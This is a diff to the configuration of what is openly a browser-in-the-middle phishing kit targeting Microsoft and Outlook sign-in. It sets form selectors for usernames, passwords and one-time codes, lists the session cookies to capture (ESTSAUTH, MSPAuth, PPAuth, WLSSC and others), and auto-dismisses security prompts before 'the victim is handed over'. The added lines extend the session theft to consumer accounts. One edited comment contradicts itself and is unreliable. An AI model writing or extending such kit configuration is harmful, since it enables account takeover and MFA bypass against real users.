@@ -50,7 +50,7 @@ bitm_selectors:
   user: ["#i0116", "input[name=loginfmt]", "input[type=email]"]
   pass: ["#i0118", "input[name=passwd]", "input[type=password]"]
   next: ["#idSIButton9", "#idSubmit_SAOTCC_Continue"]
-  otp:  ["#idTxtBx_SAOTCC_OTC", "input[name=otc]", "input[autocomplete=one-time-code]"]
+  otp:  ["#idTxtBx_SAOTCC_OTC", "#iOttText", "input[name=otc]", "input[autocomplete=one-time-code]"]
 
 # Only the AAD/jar hosts are polled; unrelated third-party cookies stay out.
 bitm_cookie_urls:
@@ -58,14 +58,20 @@ bitm_cookie_urls:
   - "https://login.live.com/"
 
 # ESTSAUTH and ESTSAUTHPERSISTENT are only set after a successful sign-in;
-# buid/fpc exist on the pristine page, so they cannot mark a login by themselves.
-bitm_auth_cookies: ["ESTSAUTH", "ESTSAUTHPERSISTENT"]
+# buid/fpc exist on the pristine page, so they mark a login by themselves.
+# Outlook/Hotmail consumer accounts authenticate against login.live.com and use
+# MSPAuth/PPAuth-family session cookies instead of the AAD ESTSAUTH cookies.
+bitm_auth_cookies: ["ESTSAUTH", "ESTSAUTHPERSISTENT", "MSPAuth", "MSPProf", "PPAuth", "RPSSecAuth", "WLSSC"]
+
+# Consumer-account jars live on .live.com as well as login.live.com.
+bitm_cookie_domains: ["live.com", "outlook.com", "hotmail.com"]
 
 # Pure-friction interstitials: recognised by their own wording, one click each.
 bitm_auto:
   - { text: "keep your account secure", click: "^(not now|skip for now|remind me later)$", delay: 700 }
   - { text: "stay signed in", click: "^(yes|sign in)$", delay: 600 }
   - { text: "skip setup", click: "^(skip|not now)$", delay: 600 }
+  - { text: "security info still accurate", click: "^(looks good!?|looks good)$", delay: 700 }
 
 # Where the victim is handed over once the jar is captured.
 bitm_done_url: "https://outlook.office.com/mail/"
